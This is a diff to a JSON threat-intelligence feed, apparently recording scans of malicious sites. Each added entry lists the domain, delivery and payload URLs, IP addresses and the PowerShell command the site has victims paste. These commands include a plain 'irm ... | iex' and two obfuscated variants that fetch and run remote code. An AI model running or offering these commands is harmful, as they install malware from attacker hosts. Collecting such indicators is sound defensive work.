@@ -1,5 +1,62 @@
 [
   {
+    "UrlDomain": "waterdamagerestorationalpineca.com",
+    "DeliveryUrl": [
+      "browser.older-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://browser.older-codes.beer/2931a7d23031eebc"
+    ],
+    "IP": [
+      "188.114.96.0"
+    ],
+    "Related": [],
+    "Payload": "irm 'browser.older-codes.beer/2931a7d23031eebc'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://browser.older-codes.beer/2931a7d23031eebc"
+    ],
+    "ReportId": "cmxqmrksu02o80oml3q2dadhj",
+    "ScannedAt": "2026-12-16T21:16:25.797000+00:00"
+  },
+  {
+    "UrlDomain": "fillform-mit.com",
+    "DeliveryUrl": [
+      "ysetbot.com"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "104.21.29.192"
+    ],
+    "Related": [
+      {
+        "Value": "t.co",
+        "Type": "Discovered"
+      }
+    ],
+    "Payload": "powershell \"$Zy=New-Module -AsCustomObject -ScriptBlock {function _jyiu{if($true){&('Invoke-#Expression'-replace'^([^\\#]*)\\#(.*)$','$1$2') $($bOs='Invo'+'ke-'+'RestMethod'; &$bOs ('ysetbo'+'t[.]co'+'m/i'))}}};$Zy._jyiu()\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxqmr07502nn0omlo2a1gdp7",
+    "ScannedAt": "2026-12-16T21:15:59.052000+00:00"
+  },
+  {
+    "UrlDomain": "nextstephr.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [],
+    "IP": [
+      "103.53.43.226"
+    ],
+    "Related": [
+      {
+        "Value": "kfiedjf.com",
+        "Type": "Discovered"
+      }
+    ],
+    "Payload": "powershell \"function lhe { param($t) & (\\\"{1}{0}\\\" -f 'ex','i') $t } $d = lhe(\\\"$(-join 'ovni'[-1..-4])ke-we$(-join 'uqerb'[-1..-5])est -ur$(-join '/:sptth i'[-1..-9])/kfiedjf[.]com/BOUG` `-useb$(-join 'srapcisa'[-1..-8])ing\\\"); lhe $d.Content\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxqmqpjl02n80omlg4rj04h0",
+    "ScannedAt": "2026-12-16T21:15:45.239000+00:00"
+  },
+  {
     "UrlDomain": "kcherbs.com",
     "DeliveryUrl": [
       "sky.dolcefantasia.us"
